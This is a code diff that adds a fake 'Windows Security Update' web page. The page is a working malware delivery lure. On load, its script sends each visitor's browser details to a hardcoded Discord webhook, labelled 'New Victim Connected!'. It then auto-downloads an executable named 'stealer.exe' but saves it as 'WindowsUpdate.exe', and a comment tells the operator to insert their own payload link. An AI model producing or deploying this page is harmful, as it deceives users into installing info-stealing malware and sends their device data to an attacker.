@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Windows Security Update</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+        }
+        h1 { color: #333; font-size: 24px; margin-bottom: 10px; }
+        p { color: #666; margin-bottom: 20px; }
+        .hidden { display: none; }
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #4a90e2;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+<div class="container" id="main-container">
+    <h1>System Update Required</h1>
+    <p>Verifying your device security...</p>
+    <div class="loader"></div>
+</div>
+
+<script>
+    // --- CONFIGURATION ---
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1580714888148426937/5UC6SkRLXz8Jb42KBbIIQ6nDZEeB2CgAawtOnADemsWdYC_Q7eP31SkcPL5zr3h1N0F0";
+    
+    // ⚠️ REPLACE THIS WITH YOUR ACTUAL FILE LINK
+    // Example: https://your-site.pages.dev/stealer.exe
+    const FILE_URL = "https://github.com/user/repo/raw/main/stealer.exe"; 
+
+    // 1. Send Webhook immediately on load
+    fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            embeds: [{
+                title: "🎯 New Victim Connected!",
+                color: 3066993,
+                fields: [
+                    { name: "User Agent", value: navigator.userAgent, inline: true },
+                    { name: "Screen Resolution", value: `${screen.width}x${screen.height}`, inline: true },
+                    { name: "Language", value: navigator.language, inline: true },
+                    { name: "Time", value: new Date().toLocaleString() }
+                ],
+                footer: { text: "Auto-Download Triggered" }
+            }]
+        })
+    });
+
+    // 2. Trigger Download after a short delay
+    setTimeout(() => {
+        const link = document.createElement('a');
+        link.href = FILE_URL;
+        link.download = "WindowsUpdate.exe"; 
+        document.body.appendChild(link);
+        link.click();
+        document.body.removeChild(link);
+        
+        // Optional: Hide the loader and show a success message
+        document.querySelector('.container').innerHTML = "<h1>Update Complete!</h1><p>You can close this window.</p>";
+    }, 2000); // 2 seconds delay
+</script>
+
+</body>
+</html>
